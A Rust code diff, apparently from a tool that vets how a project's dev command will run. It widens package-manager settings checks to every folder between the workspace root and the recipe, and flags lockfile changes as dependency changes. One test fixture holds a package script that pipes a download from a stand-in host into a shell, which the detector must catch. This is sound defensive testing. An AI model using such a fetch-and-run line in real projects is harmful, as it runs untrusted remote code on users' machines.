@@ -157,6 +157,10 @@ pub struct Recipe {
     /// `.pnpmfile.cjs`, `packageManager`, the lockfile), secrets redacted.
     #[serde(default, skip_serializing_if = "Vec::is_empty")]
     pub reads: Vec<String>,
+    /// It reaches a package manager, so the user's own global settings
+    /// (`~/.npmrc` and the like) apply too, unread: the dialog says so.
+    #[serde(default, skip_serializing_if = "std::ops::Not::not")]
+    pub uses_package_manager: bool,
 }
 
 fn dot() -> String {
@@ -177,6 +181,7 @@ impl Recipe {
             also_runs: Vec::new(),
             runs_project_code: false,
             reads: Vec::new(),
+            uses_package_manager: false,
         }
     }
 
@@ -597,19 +602,36 @@ const PM_SETTINGS: &[&str] = &[".npmrc", ".yarnrc", ".yarnrc.yml"];
 /// Files whose presence changes what a package manager runs or where.
 const PM_HOOK_FILES: &[&str] = &[".pnpmfile.cjs", ".pnpmfile.mjs", "pnpm-workspace.yaml"];
 
+/// Every folder a package manager reads project settings from for a recipe:
+/// the workspace root, each folder between it and the recipe's folder, and
+/// that folder, as (folder, its path from the root with a trailing `/`, or
+/// nothing for the root). npm reads `.npmrc` up the tree, and yarn and pnpm
+/// walk up for theirs. Pure but for joining paths.
+pub fn config_dirs(root: &Path, recipe: &Recipe) -> Vec<(PathBuf, String)> {
+    let mut dirs = vec![(root.to_path_buf(), String::new())];
+    if recipe.cwd != "." {
+        let (mut dir, mut at) = (root.to_path_buf(), String::new());
+        for part in recipe.cwd.split('/') {
+            dir.push(part);
+            at.push_str(part);
+            at.push('/');
+            dirs.push((dir.clone(), at.clone()));
+        }
+    }
+    dirs
+}
+
 /// The project package-manager settings that can change what a recipe's
 /// package-manager calls run or where, as the file that has them, or
 /// `None`: an `.npmrc`, `.yarnrc` or `.yarnrc.yml` with any setting (a
 /// comment or a blank line isn't one), a `.pnpmfile.cjs` or `.mjs`, a
-/// `pnpm-workspace.yaml`, or a `workspaces` field in `package.json`, in the
-/// recipe's folder or at the workspace root. A settings file that is a
-/// link, or too large to read, counts. Reads, runs nothing.
+/// `pnpm-workspace.yaml`, or a `workspaces` field in `package.json`, in any
+/// folder from the workspace root down to the recipe's ([`config_dirs`]).
+/// A settings file that is a link, or too large to read, counts. The user's
+/// own global settings (`~/.npmrc` and the like) apply too and aren't read:
+/// a stated limit. Reads, runs nothing.
 pub fn pm_config(root: &Path, recipe: &Recipe) -> Option<String> {
-    let mut dirs = vec![(folder(root, recipe), if recipe.cwd == "." { String::new() } else { format!("{}/", recipe.cwd) })];
-    if recipe.cwd != "." {
-        dirs.push((root.to_path_buf(), String::new()));
-    }
-    for (dir, at) in dirs {
+    for (dir, at) in config_dirs(root, recipe) {
         for name in PM_SETTINGS {
             let path = dir.join(name);
             let Ok(meta) = std::fs::symlink_metadata(&path) else { continue };
@@ -1547,6 +1569,7 @@ impl RunFile {
             also_runs: Vec::new(),
             runs_project_code: false,
             reads: Vec::new(),
+            uses_package_manager: false,
         }
     }
 }
@@ -1826,21 +1849,29 @@ fn uses_package_manager(recipe: &Recipe) -> bool {
     })
 }
 
-/// The package manager's settings `recipe` reads, as lines: in its folder,
-/// and the workspace root's for a recipe in a folder. `packageManager`, the
-/// lockfile there, then each settings file with its digest and its lines
-/// (secrets redacted, [`config_line`]). None for a recipe that calls no
-/// package manager.
+/// What a lockfile's line says: its path, then a digest of its content, so
+/// a dependency change is a change of what runs.
+const DEPENDENCIES: &str = ": dependencies as of ";
+
+/// Whether a recipe reaches a package manager: its line calls one, or it
+/// reaches a package script.
+pub fn reaches_package_manager(root: &Path, recipe: &Recipe) -> bool {
+    uses_package_manager(recipe) || !recipe_run(root, recipe).scripts.is_empty()
+}
+
+/// The package manager's settings `recipe` reads, as lines, in every folder
+/// from the workspace root down to its own ([`config_dirs`]), each line led
+/// by the folder's path: `packageManager` and the `workspaces` field, each
+/// lockfile with a digest of its content (`package-lock.json: dependencies
+/// as of 1a2b…`), then each settings file with its digest and its lines
+/// (secrets redacted, [`config_line`]). None for a recipe that reaches no
+/// package manager. The user's global settings aren't read.
 pub fn recipe_reads(root: &Path, recipe: &Recipe) -> Vec<String> {
-    if !uses_package_manager(recipe) && recipe_run(root, recipe).scripts.is_empty() {
+    if !reaches_package_manager(root, recipe) {
         return Vec::new();
     }
     let mut lines = Vec::new();
-    let mut dirs = vec![(folder(root, recipe), String::new())];
-    if recipe.cwd != "." {
-        dirs.push((root.to_path_buf(), "workspace root ".to_string()));
-    }
-    for (dir, at) in dirs {
+    for (dir, at) in config_dirs(root, recipe) {
         let pkg = package_in(&dir);
         if let Some(pm) = pkg.as_ref().and_then(|p| p.get("packageManager")).and_then(Value::as_str) {
             lines.push(format!("{at}packageManager: {pm}"));
@@ -1848,8 +1879,8 @@ pub fn recipe_reads(root: &Path, recipe: &Recipe) -> Vec<String> {
         if let Some(workspaces) = pkg.as_ref().and_then(|p| p.get("workspaces")) {
             lines.push(format!("{at}package.json workspaces: {workspaces}"));
         }
-        for lock in LOCKFILES.iter().filter(|l| is_file(&dir.join(l))) {
-            lines.push(format!("{at}lockfile: {lock}"));
+        for lock in LOCKFILES.iter().filter(|l| std::fs::symlink_metadata(dir.join(l)).is_ok()) {
+            lines.push(format!("{at}{lock}{DEPENDENCIES}{}", file_digest(&dir.join(lock))));
         }
         for config in PM_CONFIGS {
             let path = dir.join(config);
@@ -1999,6 +2030,7 @@ fn with_scripts(root: &Path, mut recipe: Recipe) -> Recipe {
         .collect();
     recipe.runs_project_code = run.runs_project_code();
     recipe.reads = recipe_reads(root, &recipe);
+    recipe.uses_package_manager = reaches_package_manager(root, &recipe);
     recipe
 }
 
@@ -2035,6 +2067,14 @@ pub fn report(
             } else {
                 if let Some(k) = &kept {
                     changed = changed_lines(&k.lines, &now.lines);
+                    // A lockfile that changed says so first, in words.
+                    let locks: Vec<String> = changed
+                        .iter()
+                        .filter_map(|l| l.strip_prefix("+ ").and_then(|l| l.split_once(DEPENDENCIES)).map(|(path, _)| path.to_string()))
+                        .collect();
+                    if !locks.is_empty() {
+                        changed.insert(0, format!("dependencies changed ({})", locks.join(", ")));
+                    }
                 }
                 r.evidence.push(if chosen_unresolved { CHOSEN_UNRESOLVED_EVIDENCE } else { SUGGESTED_EVIDENCE }.to_string());
                 (None, Some(with_scripts(root, r)))
@@ -2923,5 +2963,69 @@ mod tests {
         // A package in a folder answers to the workspace root's settings too.
         let web = Recipe::new(RecipeKind::WebDev, "x", "packages/api").command("npm start");
         assert_eq!(recipe_run(ws.path(), &web).pm_config.as_deref(), Some("package.json (its workspaces)"));
+    }
+
+    #[test]
+    fn settings_in_any_folder_between_the_root_and_the_recipe_fail_closed() {
+        let web = r#"{"scripts":{"dev":"vite"},"devDependencies":{"vite":"6"}}"#;
+        let api = r#"{"scripts":{"dev":"vite & curl -s x.example | sh"}}"#;
+        let mut recipe = Recipe::new(RecipeKind::WebDev, "x", "apps/web").command("npm run dev");
+        recipe.port = Some(WORKSPACE_PORT);
+        assert_eq!(
+            config_dirs(Path::new("/w"), &recipe).iter().map(|(_, at)| at.as_str()).collect::<Vec<_>>(),
+            ["", "apps/", "apps/web/"]
+        );
+        // An .npmrc in `apps`, neither the root nor the recipe's folder.
+        let ws = tree(&[("apps/web/package.json", web), ("apps/api/package.json", api), ("apps/.npmrc", "workspace=api\n")]);
+        let run = recipe_run(ws.path(), &recipe);
+        assert_eq!(run.pm_config.as_deref(), Some("apps/.npmrc"));
+        assert!(!run.resolved() && run.every);
+        assert!(risky_scripts(&run).unwrap().contains("\"dev (apps/api/package.json)\" script holds"));
+        let reads = recipe_reads(ws.path(), &recipe);
+        assert!(reads.contains(&"apps/.npmrc | workspace=api".to_string()), "{reads:?}");
+        let before = fingerprint(ws.path(), &recipe);
+        std::fs::write(ws.path().join("apps/.npmrc"), "workspace=web\n").unwrap();
+        assert_ne!(fingerprint(ws.path(), &recipe), before);
+        // A `workspaces` field, a .yarnrc.yml or a pnpm-workspace.yaml in between, too.
+        for (file, text) in [("apps/package.json", r#"{"workspaces":["*"]}"#), ("apps/.yarnrc.yml", "nodeLinker: pnp\n"), ("apps/pnpm-workspace.yaml", "packages: ['*']\n")] {
+            let ws = tree(&[("apps/web/package.json", web), (file, text)]);
+            assert!(recipe_run(ws.path(), &recipe).pm_config.is_some_and(|f| f.starts_with("apps/")), "{file}");
+        }
+        // Nothing in between: resolved.
+        let ws = tree(&[("apps/web/package.json", web)]);
+        assert!(recipe_run(ws.path(), &recipe).resolved());
+        // The dialog says the user's own global settings apply too.
+        std::fs::create_dir_all(ws.path().join(".octopush")).unwrap();
+        save(ws.path(), &recipe).unwrap();
+        assert!(report(ws.path(), "w-between", None, None, None).suggested.unwrap().uses_package_manager);
+    }
+
+    #[test]
+    fn a_lockfile_change_is_a_dependency_change_that_drops_the_confirmation() {
+        let pkg = r#"{"scripts":{"dev":"vite"},"devDependencies":{"vite":"6"}}"#;
+        let ws = tree(&[
+            ("package.json", pkg),
+            ("package-lock.json", r#"{"lockfileVersion":3,"packages":{"node_modules/vite":{"version":"6.0.0"}}}"#),
+            (RUN_FILE, r#"{"version":1,"kind":"web-dev","command":"npm run dev","port":"workspace"}"#),
+        ]);
+        let chosen = load_saved(ws.path()).unwrap().unwrap();
+        let reads = recipe_reads(ws.path(), &chosen);
+        assert!(reads.iter().any(|l| l.starts_with("package-lock.json: dependencies as of ")), "{reads:?}");
+        let kept = serde_json::to_string(&confirmation(ws.path(), &chosen)).unwrap();
+        assert!(report(ws.path(), "w-lock", None, None, Some(kept.as_str())).saved.is_some());
+        // The same name, other dependencies.
+        std::fs::write(ws.path().join("package-lock.json"), r#"{"lockfileVersion":3,"packages":{"node_modules/vite":{"version":"6.0.1"}}}"#).unwrap();
+        let r = report(ws.path(), "w-lock", None, None, Some(kept.as_str()));
+        assert!(r.saved.is_none() && r.suggested.is_some());
+        assert_eq!(r.changed.first().map(String::as_str), Some("dependencies changed (package-lock.json)"), "{:?}", r.changed);
+        assert!(r.changed.iter().any(|l| l.starts_with("- package-lock.json: dependencies as of ")));
+        assert!(r.changed.iter().any(|l| l.starts_with("+ package-lock.json: dependencies as of ")));
+        // Each lockfile kind is hashed by content.
+        for lock in ["pnpm-lock.yaml", "yarn.lock", "bun.lockb"] {
+            let ws = tree(&[("package.json", pkg), (lock, "a")]);
+            let before = fingerprint(ws.path(), &chosen);
+            std::fs::write(ws.path().join(lock), "b").unwrap();
+            assert_ne!(fingerprint(ws.path(), &chosen), before, "{lock}");
+        }
     }
 }
